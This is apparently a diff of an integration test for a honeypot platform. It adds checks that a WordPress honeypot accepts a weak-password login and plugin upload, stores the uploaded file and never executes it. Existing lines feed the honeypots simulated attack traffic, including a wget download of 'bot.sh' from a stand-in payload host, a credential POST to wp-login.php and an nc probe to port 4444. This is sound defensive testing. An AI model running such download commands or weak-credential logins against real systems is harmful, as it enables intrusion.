@@ -5,8 +5,8 @@ import json
 import shlex
 import time
 
-from common import (PYTHON, SENSORS, active, expect, holoscope, kubectl, now, on_sensors, pods, session, ssh, start_servers, status, together,
-                    wait_for)
+from common import (PYTHON, SENSORS, active, expect, holoscope, kubectl, now, on_sensors, pods, program, session, ssh, start_servers, status,
+                    together, wait_for)
 
 READY, STORE = "/var/lib/holoscope/capture/ready", "/srv/holoscope"
 OLD_EVENTS = "/var/lib/holoscope/capture/events/20261201.jsonl"
@@ -14,6 +14,7 @@ ROOT_EVENTS = [f"/var/lib/holoscope/{source}/events/20261201.jsonl" for source i
 SITE = {"sensor-1": "lab-1", "sensor-2": "lab-2"}
 BUCKETS = {"raw/files/": "programs", "raw/": "recordings"}
 SCRIPT = b"#!/bin/sh\necho lab\n"  # content of /bot.sh, see servers.py
+ACCOUNT = "editor garden2024"  # of honeypots/wordpress/persona.example.json
 # The connection of the check of Cowrie, which the check makes from the pod itself when the log is older than 5 minutes.
 CHECK = """
 import socket
@@ -71,6 +72,7 @@ def check_logs():
     answer = session("203.0.113.70", "cd /tmp; wget http://payload.example/bot.sh; cat bot.sh")
     ssh("internet", "curl -s -o /dev/null --interface 192.0.2.78 -d 'log=admin&pwd=collected' http://203.0.113.5/wp-login.php; "
                     "echo -n 'collected probe' | nc -w 2 -s 192.0.2.79 203.0.113.98 4444")
+    visit = json.loads(ssh("internet", f"python3 - 203.0.113.6 192.0.2.81 {ACCOUNT}", program("wordpress.py")))
     banner = kubectl(f"-n sensor-1 exec -i ds/ssh -- {PYTHON} -", CHECK)
     time.sleep(2)
     before = pods("ssh")
@@ -90,6 +92,16 @@ def check_logs():
            [e["text"] for e in output if "text" in e][-1:])
     web = [e for e in stored_lines("web-events", start) if e.get("source_ip") == "192.0.2.78"]
     expect("WordPress: the request is stored", [(e["target"], e.get("password")) for e in web] == [("/wp-login.php", "collected")], web[:1])
+    expect("WordPress: a weak password opens the administration, and a plugin can be uploaded",
+           visit["refused"] == 200 and visit["login"] == [302, "http://203.0.113.6/wp-admin/"] and visit["form"] == [200, True] and
+           visit["upload"] == [200, True], visit)
+    expect("WordPress: the uploaded files are neither executed nor served",
+           [visit[n] for n in ("lab-tool.php", "note.txt", "absent.php")] == [[200, False], [200, False], [404, False]], visit)
+    web = [e for e in stored_lines("web-events", start) if e.get("source_ip") == "192.0.2.81"]
+    kept = [f for e in web if e.get("user") == "editor" for f in e.get("files", [])]
+    expect("WordPress: the events have the results of the logins and the uploaded file", [e["login"] for e in web if "login" in e] ==
+           ["refused", "accepted"] and [(f["field"], f["name"], f["sha256"], f["kept"]) for f in kept] ==
+           [("pluginzip", "lab-tool.zip", visit["sha256"], True)], kept)
     probes = [e for e in stored_lines("scan-events", start) if e.get("data") == "collected probe"]
     expect("responder: the message is stored", len(probes) == 1, probes)
     connections = stored_lines("connections", start)
@@ -104,7 +116,8 @@ def check_logs():
            all(name == value for name, value in files.items()), sorted(files))
     captured = [json.loads(line) for line in ssh("sensor-1", "sudo sh -c 'cat /var/lib/holoscope/logs/events/*.jsonl'").splitlines()]
     kinds = {e["source"] for e in captured if e["event"] == "captured-file" and e["sha256"] in files}
-    expect("events name the source of the captured files", {"downloads", "tty"} <= kinds, kinds)
+    expect("the uploaded plugin is stored under its checksum", visit["sha256"] in files, visit["sha256"])
+    expect("events name the source of the captured files", {"downloads", "tty", "uploads"} <= kinds, kinds)
     counted = {e["source"]: e["lines"] for e in captured if e["event"] == "check-lines" and e["honeypot"] == "ssh" and e["@timestamp"] >= start}
     named = [e for e in cowrie if e.get("src_ip") == "127.0.0.1"] + [e for e in output if ",127.0.0.1] " in e.get("text", "")]
     named += [e for e in connections if "127.0.0.1" in (e.get("source_ip"), e.get("destination_ip"))]
